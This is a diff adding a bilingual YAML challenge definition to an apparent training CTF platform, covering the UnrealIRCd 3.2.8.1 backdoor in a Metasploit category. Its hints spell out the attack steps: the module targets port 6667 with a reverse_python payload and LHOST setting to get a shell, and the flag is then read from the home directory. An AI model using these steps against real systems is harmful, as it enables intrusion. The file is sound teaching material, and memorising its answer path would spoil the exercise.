@@ -1,0 +1,19 @@
+id: ctf-metasploit-unrealircd
+title: { fr: "Porte dérobée UnrealIRCd 3.2.8.1", en: "UnrealIRCd 3.2.8.1 backdoor" }
+category: TrainingMetasploit
+points: 20
+visibility: public
+order: 90
+validation:
+  type: flag
+  dynamic: true
+  prefix: ESNA_metasploit_unrealircd_
+  max_attempts: null
+hints:
+  - { fr: "Utilisez le module trouvé au [challenge précédent](#c-ctf-metasploit-irc-module) contre le port 6667 de l'instance.",
+      en: "Use the module found in the [previous challenge](#c-ctf-metasploit-irc-module) against the instance's port 6667." }
+  - { fr: "`set PAYLOAD cmd/unix/reverse_python` et `set LHOST eth0`, comme pour vsftpd (voir le [challenge vsftpd](#c-ctf-metasploit-vsftpd-234)).",
+      en: "`set PAYLOAD cmd/unix/reverse_python` and `set LHOST eth0`, as for vsftpd (see the [vsftpd challenge](#c-ctf-metasploit-vsftpd-234))." }
+  - { fr: "Une fois le shell obtenu, le flag est dans le dossier personnel de l'utilisateur connecté.",
+      en: "Once you have a shell, the flag sits in the connected user's home directory." }
+box: ctf-metasploit
